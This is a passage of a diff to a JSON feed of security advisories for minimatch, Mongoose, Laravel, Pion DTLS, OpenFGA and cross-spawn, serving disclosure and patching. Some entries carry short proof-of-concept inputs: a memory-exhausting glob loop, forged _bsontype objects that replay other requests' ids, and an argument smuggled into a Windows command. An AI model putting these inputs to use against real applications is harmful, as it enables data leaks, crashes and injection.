< 4; i++) {\n  const pattern = `{1..100000}/unique-${i}`\n  minimatch('no-match', pattern, { optimizationLevel: 2 })\n  global.gc()\n  console.log(i + 1, process.memoryUsage())\n}\n```\n\nOn 11.0.4, the process terminates with:\n\n```text\nFATAL ERROR: Ineffective mark-compacts near heap limit\nAllocation failed - JavaScript heap out of memory\n```\n\nThe same command exits normally on 11.0.1. With three calls and the normal heap limit, forced-GC heap grew from 4.36 MB to 112.27 MB and RSS from 50.9 MB to 262.7 MB.\n\nAs a smaller repeated control, ten independent processes each compiled ten unique 5,000-expansion patterns. On 11.0.4 the cached top-level function retained a median 17,371,504 heap bytes after forced GC. The direct `new Minimatch()` control retained 234,000 bytes, and the 11.0.1 top-level function showed no measurable retained-heap growth.\n\n## Impact\n\nApplications that accept attacker-controlled glob patterns and call the top-level `minimatch()` function can be crashed through memory exhaustion. Applications using only trusted patterns are not exposed. No confidentiality, integrity, filesystem, or code-execution impact is claimed.\n\nConfirmed affected: 11.0.3 through 11.0.7. No patched version is currently available.\n\n## Suggested remediation\n\nBound the cache by total retained weight or expansion count and do not cache large compiled patterns. Removing the global cache or making it opt-in for trusted patterns would also prevent the retention",
+      "publishedAt": "2026-12-01T18:05:29Z",
+      "updatedAt": "2026-12-01T18:05:30Z",
+      "url": "https://github.com/advisories/GHSA-hqmv-qgp3-jx75",
+      "references": [
+        "https://github.com/isaacs/minimatch/security/advisories/GHSA-hqmv-qgp3-jx75",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-140007",
+        "https://github.com/isaacs/minimatch/commit/d70a7bbc73140bd771daf5c30869b28dbc48929c",
+        "https://github.com/advisories/GHSA-hqmv-qgp3-jx75"
+      ],
+      "patchUrls": [
+        "https://github.com/isaacs/minimatch/commit/d70a7bbc73140bd771daf5c30869b28dbc48929c"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "minimatch",
+          "ge": "11.0.3",
+          "lt": "11.0.8",
+          "id": "CVE-2026-140007",
+          "ghsaId": "GHSA-hqmv-qgp3-jx75",
+          "cve": "CVE-2026-140007",
+          "cwe": "CWE-400",
+          "sev": "medium",
+          "note": "minimatch: Global pattern cache retains large expansions, enabling memory exhaustion"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0072
+    },
+    {
       "id": "CVE-2026-68539",
       "ghsaId": "GHSA-vw2v-g4x7-xcqg",
       "cve": "CVE-2026-68539",
@@ -12635,6 +13140,42 @@
       ],
       "kev": false,
       "epss": 0.0071
+    },
+    {
+      "id": "CVE-2026-142608",
+      "ghsaId": "GHSA-rxm2-55pg-68q6",
+      "cve": "CVE-2026-142608",
+      "cwe": "CWE-843",
+      "sev": "low",
+      "summary": "Mongoose: Plain objects with a forged _bsontype bypass ObjectId and String casting, leaking and replaying data from other command",
+      "description": "### Summary\n\nFrom 6.3.5-6.13.12, Mongoose 6 decides whether a value is a BSON type by checking only its _bsontype property. A plain object such as {\"_bsontype\":\"ObjectID\",\"id\":\"\"} therefore passes the ObjectId cast. bson 4.x then writes no id bytes but still advances 12 bytes in its serialization buffer, so the value sent to MongoDB is whatever the previous command left at that offset. Request bodies, cookies and Express 4 query strings can all produce such an object. sanitizeFilter doesn’t catch it because it has no $ keys.\n\n### Details\n\n`lib/helpers/isBsonType.js` returned true for any object whose `_bsontype` matched. This led to three problems:\n\n1. Queries by id replay another request’s id. findById(forged) sends the `_id` from the last command with the same layout, such as another request’s `findById` on the same collection. Likewise, `findByIdAndDelete(forged)` and `findByIdAndUpdate(forged)` act on the document another request just modified with `findOneAndUpdate`. This works with `sanitizeFilter` on.\n2. Stored ObjectIds leak command bytes. `create()`, `$set` and other writes store 12 bytes of earlier commands, such as filter values and updated fields. Anyone who can read the document can read those bytes. This happens in the default configuration.\n3. Forged regexes on String paths. `{\"_bsontype\":\"BSONRegExp\",\"pattern\":\"^a\",\"options\":\"\"}` passes the String query cast and is sent as a regular expression, bypassing sanitizeFilter.\n\n`mongoose.isObjectIdOrHexString()` also returns true for the forged object.\n\nThe fix makes `isBsonType()` ignore `_bsontype` when it is an own property. bson defines `_bsontype` on the prototype (except for the `Timestamp` class, which Mongoose does not check), so real bson values still pass.\n\n### Proof of concept\n\n```javascript\nmongoose.set('sanitizeFilter', true);\nconst User = mongoose.model('User', new mongoose.Schema({ email: String, password: String }));\nconst Comment = mongoose.model('Comment', new mongoose.Schema({ post: mongoose.ObjectId }));\nconst alice = await User.create({ email: 'alice@example.com', password: 'S3cret' });\nconst forged = () => JSON.parse('{\"_bsontype\":\"ObjectID\",\"id\":\"\"}');\n\n// 1. Query by id: replays the _id from the previous command\nawait User.findById(alice._id); // another request\nawait User.findById(forged()); // alice's document\n\n// 2. String path: forged BSONRegExp is sent as a regex\nawait User.findOne({ password: JSON.parse('{\"_bsontype\":\"BSONRegExp\",\"pattern\":\"^S3\",\"options\":\"\"}') }); //",
+      "publishedAt": "2026-12-03T00:29:57Z",
+      "updatedAt": "2026-12-03T00:29:57Z",
+      "url": "https://github.com/advisories/GHSA-rxm2-55pg-68q6",
+      "references": [
+        "https://github.com/Automattic/mongoose/security/advisories/GHSA-rxm2-55pg-68q6",
+        "https://github.com/Automattic/mongoose/commit/61d7d7829716d4728d250aa0f0c712f318cf2aad",
+        "https://github.com/advisories/GHSA-rxm2-55pg-68q6"
+      ],
+      "patchUrls": [
+        "https://github.com/Automattic/mongoose/commit/61d7d7829716d4728d250aa0f0c712f318cf2aad"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "mongoose",
+          "ge": "6.3.5",
+          "lt": "6.13.13",
+          "id": "CVE-2026-142608",
+          "ghsaId": "GHSA-rxm2-55pg-68q6",
+          "cve": "CVE-2026-142608",
+          "cwe": "CWE-843",
+          "sev": "low",
+          "note": "Mongoose: Plain objects with a forged _bsontype bypass ObjectId and String casting, leaking and replaying data from other command"
+        }
+      ],
+      "kev": false,
+      "epss": 0.007
     },
     {
       "id": "CVE-2026-140234",
@@ -12990,6 +13531,127 @@
           "cwe": "CWE-200",
           "sev": "high",
           "note": "Mongoose: sanitizeProjection can be bypassed to include fields deselected with `select: false`"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0069
+    },
+    {
+      "id": "CVE-2026-142650",
+      "ghsaId": "GHSA-hmj2-jgmw-v4m4",
+      "cve": "CVE-2026-142650",
+      "cwe": "CWE-89",
+      "sev": "medium",
+      "summary": "Laravel: SQL Injection in Laravel PostgreSQL Query Grammar",
+      "description": "Laravel's PostgreSQL Query Grammar does not escape embedded single quotes in JSON path attributes when compiling non-raw Query Builder APIs.\n\nA user-influenced JSON path / identifier segment can break out of the single-quoted SQL string literal context used by PostgreSQL JSON operators. \n\n### Impact\nThis can lead to SQL structure injection and WHERE-condition manipulation when an application passes user-influenced JSON path input into affected Query Builder APIs.\n\n### Patches\n[#60923](https://github.com/laravel/framework/pull/60923) \n[#61192](https://github.com/laravel/framework/pull/61192)",
+      "publishedAt": "2026-12-03T18:19:30Z",
+      "updatedAt": "2026-12-03T18:19:34Z",
+      "url": "https://github.com/advisories/GHSA-hmj2-jgmw-v4m4",
+      "references": [
+        "https://github.com/laravel/framework/security/advisories/GHSA-hmj2-jgmw-v4m4",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-142650",
+        "https://github.com/laravel/framework/pull/60923",
+        "https://github.com/laravel/framework/pull/61192",
+        "https://github.com/laravel/framework/commit/344fcc35a76eb294aeb67ac4b1b9c5b25d2a38f6",
+        "https://github.com/laravel/framework/commit/d74baa412fc57ccbd19cfb64ecd33f38c42ee352",
+        "https://github.com/laravel/framework/releases/tag/v12.67.0",
+        "https://github.com/laravel/framework/releases/tag/v13.24.0",
+        "https://github.com/advisories/GHSA-hmj2-jgmw-v4m4"
+      ],
+      "patchUrls": [
+        "https://github.com/laravel/framework/pull/60923",
+        "https://github.com/laravel/framework/pull/61192",
+        "https://github.com/laravel/framework/commit/344fcc35a76eb294aeb67ac4b1b9c5b25d2a38f6",
+        "https://github.com/laravel/framework/commit/d74baa412fc57ccbd19cfb64ecd33f38c42ee352"
+      ],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "laravel/framework",
+          "ge": "13.0.0",
+          "lt": "13.24.0",
+          "id": "CVE-2026-142650",
+          "ghsaId": "GHSA-hmj2-jgmw-v4m4",
+          "cve": "CVE-2026-142650",
+          "cwe": "CWE-89",
+          "sev": "medium",
+          "note": "Laravel: SQL Injection in Laravel PostgreSQL Query Grammar"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "laravel/framework",
+          "lt": "12.67.0",
+          "id": "CVE-2026-142650",
+          "ghsaId": "GHSA-hmj2-jgmw-v4m4",
+          "cve": "CVE-2026-142650",
+          "cwe": "CWE-89",
+          "sev": "medium",
+          "note": "Laravel: SQL Injection in Laravel PostgreSQL Query Grammar"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0069
+    },
+    {
+      "id": "CVE-2026-135390",
+      "ghsaId": "GHSA-cqhp-ggp7-58qj",
+      "cve": "CVE-2026-135390",
+      "cwe": "CWE-287",
+      "sev": "high",
+      "summary": "Pion DTLS: Client authentication bypass when client and server connections share a session store",
+      "description": "### Summary\n\nPion DTLS does not distinguish sessions created by a client from sessions created by a server. When an application shares a SessionStore between its outbound connections and its listener, a malicious server previously contacted by the application can reuse the outbound session to bypass the listener's authentication requirements. This doesn't affect webrtc users.\n\nDiscovered by Anthropic's OSS Scanner `ANT-2026-ALO2G36N`\n\n### Details\n\nThe attacker must have completed an outbound connection initiated by the application, retain that connection's session secret, and be able to reach the application's listener. No credentials accepted by the listener are required.\n\nDuring DTLS 1.2 resumption, the listener looks up the peer-supplied session ID and accepts the returned session without checking which role created it. Client sessions are stored under a key derived from the remote address and server name. The malicious server can use that key to select the client's cached session and complete the handshake using the master secret it already knows.\n\n### Impact\n\nThe listener then accepts application data without running its normal PSK callback or client-certificate authentication checks. For example, a server trusted only for an outbound connection can gain access to a listener that requires a different PSK or a client certificate.\n\nThe fix https://github.com/pion/dtls/commit/2b234cd7174fc758372de0e479fc66515f54f631",
+      "publishedAt": "2026-12-03T01:53:00Z",
+      "updatedAt": "2026-12-03T01:53:01Z",
+      "url": "https://github.com/advisories/GHSA-cqhp-ggp7-58qj",
+      "references": [
+        "https://github.com/pion/dtls/security/advisories/GHSA-cqhp-ggp7-58qj",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-135390",
+        "https://github.com/pion/dtls/pull/1234",
+        "https://github.com/pion/dtls/commit/2b234cd7174fc758372de0e479fc66515f54f631",
+        "https://github.com/pion/dtls/commit/b8359836b8941ff2a37ad50fb23f801edebeece8",
+        "https://github.com/pion/dtls/releases/tag/v3.1.14",
+        "https://github.com/pion/dtls/releases/tag/v4.0.0-rc.6",
+        "https://github.com/advisories/GHSA-cqhp-ggp7-58qj"
+      ],
+      "patchUrls": [
+        "https://github.com/pion/dtls/pull/1234",
+        "https://github.com/pion/dtls/commit/2b234cd7174fc758372de0e479fc66515f54f631",
+        "https://github.com/pion/dtls/commit/b8359836b8941ff2a37ad50fb23f801edebeece8"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/pion/dtls/v2",
+          "ge": "2.1.0",
+          "le": "2.2.12",
+          "id": "CVE-2026-135390",
+          "ghsaId": "GHSA-cqhp-ggp7-58qj",
+          "cve": "CVE-2026-135390",
+          "cwe": "CWE-287",
+          "sev": "high",
+          "note": "Pion DTLS: Client authentication bypass when client and server connections share a session store"
+        },
+        {
+          "ecosystem": "go",
+          "name": "github.com/pion/dtls/v3",
+          "lt": "3.1.14",
+          "id": "CVE-2026-135390",
+          "ghsaId": "GHSA-cqhp-ggp7-58qj",
+          "cve": "CVE-2026-135390",
+          "cwe": "CWE-287",
+          "sev": "high",
+          "note": "Pion DTLS: Client authentication bypass when client and server connections share a session store"
+        },
+        {
+          "ecosystem": "go",
+          "name": "github.com/pion/dtls/v4",
+          "lt": "4.0.0-rc.6",
+          "id": "CVE-2026-135390",
+          "ghsaId": "GHSA-cqhp-ggp7-58qj",
+          "cve": "CVE-2026-135390",
+          "cwe": "CWE-287",
+          "sev": "high",
+          "note": "Pion DTLS: Client authentication bypass when client and server connections share a session store"
         }
       ],
       "kev": false,
@@ -13438,44 +14100,6 @@
           "cwe": "CWE-770",
           "sev": "high",
           "note": "Laravel: Numeric validation can exhaust resources via extreme exponent input"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0068
-    },
-    {
-      "id": "CVE-2026-137181",
-      "ghsaId": "GHSA-637h-v79h-mvqf",
-      "cve": "CVE-2026-137181",
-      "cwe": "CWE-863",
-      "sev": "high",
-      "summary": "OpenFGA: Request timeouts can cause OpenFGA to grant unauthorized access",
-      "description": "In OpenFGA, the Check or BatchCheck APIs, as well as ListObjects or StreamedListObjects with `--listObjects-pipeline-enabled=false`, could return incorrect results.\n\n### Preconditions\n\nThis applies if all of the following are true:\n\n1. An application uses Check, BatchCheck, or ListObjects/StreamedListObjects with `--listObjects-pipeline-enabled=false` to enforce access, and\n2. The authorization model contains a relation that (directly or through other relations) uses `and`, `or` or `but not`, and\n3. One of the following occurs:\n    - A request reaches its server-side deadline (`--request-timeout`, or `--listObjects-deadline` for ListObjects) before evaluation finishes. That request could return an incorrect result.\n    - Check query caching is enabled (`--check-query-cache-enabled`) and a Check is cancelled before it finishes due to a client cancellation, a deadline, or OpenFGA cancelling a branch once another branch has settled the result. The check could cache an incorrect result that later requests reuse.\n\n### Fix\n\nUpgrade to OpenFGA v1.23.0 or greater.\n\n### Acknowledgements\n\nOpenFGA would like to thank @andrewloux for the discovery, responsible disclosure, and remediation.",
-      "publishedAt": "2026-12-01T02:54:09Z",
-      "updatedAt": "2026-12-01T02:54:10Z",
-      "url": "https://github.com/advisories/GHSA-637h-v79h-mvqf",
-      "references": [
-        "https://github.com/openfga/openfga/security/advisories/GHSA-637h-v79h-mvqf",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-137181",
-        "https://github.com/openfga/openfga/commit/9b420733fc2ef7607e3287405ebaad144c90775e",
-        "https://github.com/openfga/openfga/releases/tag/v1.23.0",
-        "https://github.com/advisories/GHSA-637h-v79h-mvqf"
-      ],
-      "patchUrls": [
-        "https://github.com/openfga/openfga/commit/9b420733fc2ef7607e3287405ebaad144c90775e"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/openfga/openfga",
-          "ge": "1.10.3",
-          "lt": "1.23.0",
-          "id": "CVE-2026-137181",
-          "ghsaId": "GHSA-637h-v79h-mvqf",
-          "cve": "CVE-2026-137181",
-          "cwe": "CWE-863",
-          "sev": "high",
-          "note": "OpenFGA: Request timeouts can cause OpenFGA to grant unauthorized access"
         }
       ],
       "kev": false,
@@ -14790,6 +15414,58 @@
       ],
       "kev": false,
       "epss": 0.0063
+    },
+    {
+      "id": "CVE-2026-142649",
+      "ghsaId": "GHSA-h2hg-mfj4-rg7q",
+      "cve": "CVE-2026-142649",
+      "cwe": "CWE-697",
+      "sev": "medium",
+      "summary": "Laravel: `in` / `Rule::in` validation rule bypass via loose comparison",
+      "description": "## Summary\n\nThe `in` validation rule (and `Rule::in`, and `not_in` via the same code) compares\nthe scalar input to the allowlist with a **non-strict** `in_array()`. PHP 8 then\ncompares numeric strings numerically, so many values that are **not literally in\nthe list** pass validation — including whitespace-padded, leading-zero,\nsigned, and scientific-notation forms, and an embedded newline. The value\nreturned by `validated()` / `valid()` is the **raw, un-canonicalized** input, so\nthe attacker-controlled bytes flow through to the application even though the\nrule was supposed to constrain them to a fixed set.\n\nThe array branch of the same method already compares as strings\n(`array_diff`), so this is an internal inconsistency, not intended behavior.\n\n## Impact\n\nAny allowlist of numeric values — feature flags (`in:0,1`), status codes,\nrole/tenant/enum IDs stored as integers may be bypassed with an\nequivalent-but-not-identical representation. \n\n## Patched\nFixed in [#61146](https://github.com/laravel/framework/pull/61146) \n\n## Reported by\n— Sergey Sannikov, GitHub @semx",
+      "publishedAt": "2026-12-03T18:54:45Z",
+      "updatedAt": "2026-12-03T18:54:46Z",
+      "url": "https://github.com/advisories/GHSA-h2hg-mfj4-rg7q",
+      "references": [
+        "https://github.com/laravel/framework/security/advisories/GHSA-h2hg-mfj4-rg7q",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-142649",
+        "https://github.com/laravel/framework/pull/61146",
+        "https://github.com/laravel/framework/commit/0db83d4177675d9290bee91f33f90b2b5828e56e",
+        "https://github.com/laravel/framework/releases/tag/v12.67.0",
+        "https://github.com/laravel/framework/releases/tag/v13.26.0",
+        "https://github.com/advisories/GHSA-h2hg-mfj4-rg7q"
+      ],
+      "patchUrls": [
+        "https://github.com/laravel/framework/pull/61146",
+        "https://github.com/laravel/framework/commit/0db83d4177675d9290bee91f33f90b2b5828e56e"
+      ],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "laravel/framework",
+          "lt": "12.67.0",
+          "id": "CVE-2026-142649",
+          "ghsaId": "GHSA-h2hg-mfj4-rg7q",
+          "cve": "CVE-2026-142649",
+          "cwe": "CWE-697",
+          "sev": "medium",
+          "note": "Laravel: `in` / `Rule::in` validation rule bypass via loose comparison"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "laravel/framework",
+          "ge": "13.0.0",
+          "lt": "13.26.0",
+          "id": "CVE-2026-142649",
+          "ghsaId": "GHSA-h2hg-mfj4-rg7q",
+          "cve": "CVE-2026-142649",
+          "cwe": "CWE-697",
+          "sev": "medium",
+          "note": "Laravel: `in` / `Rule::in` validation rule bypass via loose comparison"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0062
     },
     {
       "id": "CVE-2026-140000",
@@ -16317,6 +16993,58 @@
       "epss": 0.0059
     },
     {
+      "id": "CVE-2026-142648",
+      "ghsaId": "GHSA-gvpq-g4gw-8p4x",
+      "cve": "CVE-2026-142648",
+      "cwe": "CWE-863",
+      "sev": "medium",
+      "summary": "Laravel: Storage Signed URL Mode Confusion",
+      "description": "A temporary signed read URL for a private local-storage object can be replayed as a `PUT` upload to the same URL path. The route signature authenticates only the URL and query string, while the read/write mode is determined later from request input. \n\n### Impact\nThis vulnerability allows overwrite of files using a read-only temporary signed URL.\n\n### Patches\nPatched in [#61145](https://github.com/laravel/framework/pull/61145)",
+      "publishedAt": "2026-12-03T18:42:12Z",
+      "updatedAt": "2026-12-03T18:42:13Z",
+      "url": "https://github.com/advisories/GHSA-gvpq-g4gw-8p4x",
+      "references": [
+        "https://github.com/laravel/framework/security/advisories/GHSA-gvpq-g4gw-8p4x",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-142648",
+        "https://github.com/laravel/framework/pull/61145",
+        "https://github.com/laravel/framework/commit/2d3d4655f4bba6da039d6a3467c16dc89369c0c2",
+        "https://github.com/laravel/framework/releases/tag/v12.67.0",
+        "https://github.com/laravel/framework/releases/tag/v13.26.0",
+        "https://github.com/advisories/GHSA-gvpq-g4gw-8p4x"
+      ],
+      "patchUrls": [
+        "https://github.com/laravel/framework/pull/61145",
+        "https://github.com/laravel/framework/commit/2d3d4655f4bba6da039d6a3467c16dc89369c0c2"
+      ],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "laravel/framework",
+          "ge": "13.0.0",
+          "lt": "13.26.0",
+          "id": "CVE-2026-142648",
+          "ghsaId": "GHSA-gvpq-g4gw-8p4x",
+          "cve": "CVE-2026-142648",
+          "cwe": "CWE-863",
+          "sev": "medium",
+          "note": "Laravel: Storage Signed URL Mode Confusion"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "laravel/framework",
+          "lt": "12.67.0",
+          "id": "CVE-2026-142648",
+          "ghsaId": "GHSA-gvpq-g4gw-8p4x",
+          "cve": "CVE-2026-142648",
+          "cwe": "CWE-863",
+          "sev": "medium",
+          "note": "Laravel: Storage Signed URL Mode Confusion"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0059
+    },
+    {
       "id": "CVE-2026-140251",
       "ghsaId": "GHSA-98v3-7xjr-fg83",
       "cve": "CVE-2026-140251",
@@ -16525,71 +17253,6 @@
       "epss": 0.0059
     },
     {
-      "id": "CVE-2026-135390",
-      "ghsaId": "GHSA-cqhp-ggp7-58qj",
-      "cve": "CVE-2026-135390",
-      "cwe": "CWE-287",
-      "sev": "high",
-      "summary": "Pion DTLS: Client authentication bypass when client and server connections share a session store",
-      "description": "### Summary\n\nPion DTLS does not distinguish sessions created by a client from sessions created by a server. When an application shares a SessionStore between its outbound connections and its listener, a malicious server previously contacted by the application can reuse the outbound session to bypass the listener's authentication requirements. This doesn't affect webrtc users.\n\nDiscovered by Anthropic's OSS Scanner `ANT-2026-ALO2G36N`\n\n### Details\n\nThe attacker must have completed an outbound connection initiated by the application, retain that connection's session secret, and be able to reach the application's listener. No credentials accepted by the listener are required.\n\nDuring DTLS 1.2 resumption, the listener looks up the peer-supplied session ID and accepts the returned session without checking which role created it. Client sessions are stored under a key derived from the remote address and server name. The malicious server can use that key to select the client's cached session and complete the handshake using the master secret it already knows.\n\n### Impact\n\nThe listener then accepts application data without running its normal PSK callback or client-certificate authentication checks. For example, a server trusted only for an outbound connection can gain access to a listener that requires a different PSK or a client certificate.\n\nThe fix https://github.com/pion/dtls/commit/2b234cd7174fc758372de0e479fc66515f54f631",
-      "publishedAt": "2026-12-03T01:53:00Z",
-      "updatedAt": "2026-12-03T01:53:01Z",
-      "url": "https://github.com/advisories/GHSA-cqhp-ggp7-58qj",
-      "references": [
-        "https://github.com/pion/dtls/security/advisories/GHSA-cqhp-ggp7-58qj",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-135390",
-        "https://github.com/pion/dtls/pull/1234",
-        "https://github.com/pion/dtls/commit/2b234cd7174fc758372de0e479fc66515f54f631",
-        "https://github.com/pion/dtls/commit/b8359836b8941ff2a37ad50fb23f801edebeece8",
-        "https://github.com/pion/dtls/releases/tag/v3.1.14",
-        "https://github.com/pion/dtls/releases/tag/v4.0.0-rc.6",
-        "https://github.com/advisories/GHSA-cqhp-ggp7-58qj"
-      ],
-      "patchUrls": [
-        "https://github.com/pion/dtls/pull/1234",
-        "https://github.com/pion/dtls/commit/2b234cd7174fc758372de0e479fc66515f54f631",
-        "https://github.com/pion/dtls/commit/b8359836b8941ff2a37ad50fb23f801edebeece8"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/pion/dtls/v2",
-          "ge": "2.1.0",
-          "le": "2.2.12",
-          "id": "CVE-2026-135390",
-          "ghsaId": "GHSA-cqhp-ggp7-58qj",
-          "cve": "CVE-2026-135390",
-          "cwe": "CWE-287",
-          "sev": "high",
-          "note": "Pion DTLS: Client authentication bypass when client and server connections share a session store"
-        },
-        {
-          "ecosystem": "go",
-          "name": "github.com/pion/dtls/v3",
-          "lt": "3.1.14",
-          "id": "CVE-2026-135390",
-          "ghsaId": "GHSA-cqhp-ggp7-58qj",
-          "cve": "CVE-2026-135390",
-          "cwe": "CWE-287",
-          "sev": "high",
-          "note": "Pion DTLS: Client authentication bypass when client and server connections share a session store"
-        },
-        {
-          "ecosystem": "go",
-          "name": "github.com/pion/dtls/v4",
-          "lt": "4.0.0-rc.6",
-          "id": "CVE-2026-135390",
-          "ghsaId": "GHSA-cqhp-ggp7-58qj",
-          "cve": "CVE-2026-135390",
-          "cwe": "CWE-287",
-          "sev": "high",
-          "note": "Pion DTLS: Client authentication bypass when client and server connections share a session store"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0058
-    },
-    {
       "id": "CVE-2026-126299",
       "ghsaId": "GHSA-89p3-fcch-88ph",
       "cve": "CVE-2026-126299",
@@ -16752,42 +17415,6 @@
       ],
       "kev": false,
       "epss": 0.0058
-    },
-    {
-      "id": "CVE-2026-142608",
-      "ghsaId": "GHSA-rxm2-55pg-68q6",
-      "cve": "CVE-2026-142608",
-      "cwe": "CWE-843",
-      "sev": "low",
-      "summary": "Mongoose: Plain objects with a forged _bsontype bypass ObjectId and String casting, leaking and replaying data from other command",
-      "description": "### Summary\n\nFrom 6.3.5-6.13.12, Mongoose 6 decides whether a value is a BSON type by checking only its _bsontype property. A plain object such as {\"_bsontype\":\"ObjectID\",\"id\":\"\"} therefore passes the ObjectId cast. bson 4.x then writes no id bytes but still advances 12 bytes in its serialization buffer, so the value sent to MongoDB is whatever the previous command left at that offset. Request bodies, cookies and Express 4 query strings can all produce such an object. sanitizeFilter doesn’t catch it because it has no $ keys.\n\n### Details\n\n`lib/helpers/isBsonType.js` returned true for any object whose `_bsontype` matched. This led to three problems:\n\n1. Queries by id replay another request’s id. findById(forged) sends the `_id` from the last command with the same layout, such as another request’s `findById` on the same collection. Likewise, `findByIdAndDelete(forged)` and `findByIdAndUpdate(forged)` act on the document another request just modified with `findOneAndUpdate`. This works with `sanitizeFilter` on.\n2. Stored ObjectIds leak command bytes. `create()`, `$set` and other writes store 12 bytes of earlier commands, such as filter values and updated fields. Anyone who can read the document can read those bytes. This happens in the default configuration.\n3. Forged regexes on String paths. `{\"_bsontype\":\"BSONRegExp\",\"pattern\":\"^a\",\"options\":\"\"}` passes the String query cast and is sent as a regular expression, bypassing sanitizeFilter.\n\n`mongoose.isObjectIdOrHexString()` also returns true for the forged object.\n\nThe fix makes `isBsonType()` ignore `_bsontype` when it is an own property. bson defines `_bsontype` on the prototype (except for the `Timestamp` class, which Mongoose does not check), so real bson values still pass.\n\n### Proof of concept\n\n```javascript\nmongoose.set('sanitizeFilter', true);\nconst User = mongoose.model('User', new mongoose.Schema({ email: String, password: String }));\nconst Comment = mongoose.model('Comment', new mongoose.Schema({ post: mongoose.ObjectId }));\nconst alice = await User.create({ email: 'alice@example.com', password: 'S3cret' });\nconst forged = () => JSON.parse('{\"_bsontype\":\"ObjectID\",\"id\":\"\"}');\n\n// 1. Query by id: replays the _id from the previous command\nawait User.findById(alice._id); // another request\nawait User.findById(forged()); // alice's document\n\n// 2. String path: forged BSONRegExp is sent as a regex\nawait User.findOne({ password: JSON.parse('{\"_bsontype\":\"BSONRegExp\",\"pattern\":\"^S3\",\"options\":\"\"}') }); //",
-      "publishedAt": "2026-12-03T00:29:57Z",
-      "updatedAt": "2026-12-03T00:29:57Z",
-      "url": "https://github.com/advisories/GHSA-rxm2-55pg-68q6",
-      "references": [
-        "https://github.com/Automattic/mongoose/security/advisories/GHSA-rxm2-55pg-68q6",
-        "https://github.com/Automattic/mongoose/commit/61d7d7829716d4728d250aa0f0c712f318cf2aad",
-        "https://github.com/advisories/GHSA-rxm2-55pg-68q6"
-      ],
-      "patchUrls": [
-        "https://github.com/Automattic/mongoose/commit/61d7d7829716d4728d250aa0f0c712f318cf2aad"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "mongoose",
-          "ge": "6.3.5",
-          "lt": "6.13.13",
-          "id": "CVE-2026-142608",
-          "ghsaId": "GHSA-rxm2-55pg-68q6",
-          "cve": "CVE-2026-142608",
-          "cwe": "CWE-843",
-          "sev": "low",
-          "note": "Mongoose: Plain objects with a forged _bsontype bypass ObjectId and String casting, leaking and replaying data from other command"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0057
     },
     {
       "id": "CVE-2026-142594",
@@ -17124,149 +17751,6 @@
       "epss": 0.0057
     },
     {
-      "id": "CVE-2026-137198",
-      "ghsaId": "GHSA-m6qr-m48x-3xhh",
-      "cve": "CVE-2026-137198",
-      "cwe": "CWE-88",
-      "sev": "high",
-      "summary": "cross-spawn: Argument injection on Windows via backslashes before a double quote",
-      "description": "### Impact\n\nOn Windows, when `cross-spawn` runs a command through `cmd.exe`, it quotes each argument and doubles the backslashes that precede a double quote or the end of the argument, so that they aren't taken as escaping the quote.\n\nSince `7.0.4`, `7.0.5` and `6.0.6`, which changed the regular expressions to fix a ReDoS vulnerability (GHSA-3xgq-45jj-v275), backslash runs weren't doubled correctly: `7.0.4` didn't double them at all, and `7.0.5`, `7.0.6` and `6.0.6` added only one backslash to each run. An argument with two or more backslashes before a double quote, or at its end, had its closing quote escaped, which let it split into extra arguments or swallow the next ones:\n\n```js\nconst spawn = require('cross-spawn');\n\n// On Windows, the program received two arguments: `x\\\\` and `--evil`\nspawn.sync('foo.cmd', ['x\\\\\\\\\" --evil']);\n```\n\nThe caller can't tell: the command still exits successfully and nothing is written to stderr. Even an ordinary directory path such as `C:\\some\\dir\\\\` makes the caller's following arguments disappear.\n\nApplications are affected if they pass untrusted input as arguments to a command that runs through `cmd.exe` on Windows, which includes every npm cmd-shim in `node_modules/.bin`. The impact depends on the program: one that accepts extra arguments may act on the injected ones, e.g. a tool called with `--check` receiving an injected `--write`, while one that rejects an unexpected argument fails instead. This doesn't allow running other commands. Other platforms aren't affected.\n\n### Patches\n\nThis is fixed in `7.1.0` and `6.0.7`, which escape backslashes with a loop that handles any number of them in linear time.\n\n### Workarounds\n\nValidate untrusted input so that only a safe subset is allowed.\n\n### Credits\n\nMOXY Studio thanks Duong Bui Thai ([LinkedIn](https://www.linkedin.com/in/thaiducng/)) for privately reporting this vulnerability, and both @trackoor and @ogffx for independently reporting and fixing it in #188 and #190.",
-      "publishedAt": "2026-12-04T00:14:09Z",
-      "updatedAt": "2026-12-04T00:14:11Z",
-      "url": "https://github.com/advisories/GHSA-m6qr-m48x-3xhh",
-      "references": [
-        "https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-m6qr-m48x-3xhh",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-137198",
-        "https://github.com/moxystudio/node-cross-spawn/issues/188",
-        "https://github.com/moxystudio/node-cross-spawn/pull/160",
-        "https://github.com/moxystudio/node-cross-spawn/pull/162",
-        "https://github.com/moxystudio/node-cross-spawn/pull/191",
-        "https://github.com/moxystudio/node-cross-spawn/pull/192",
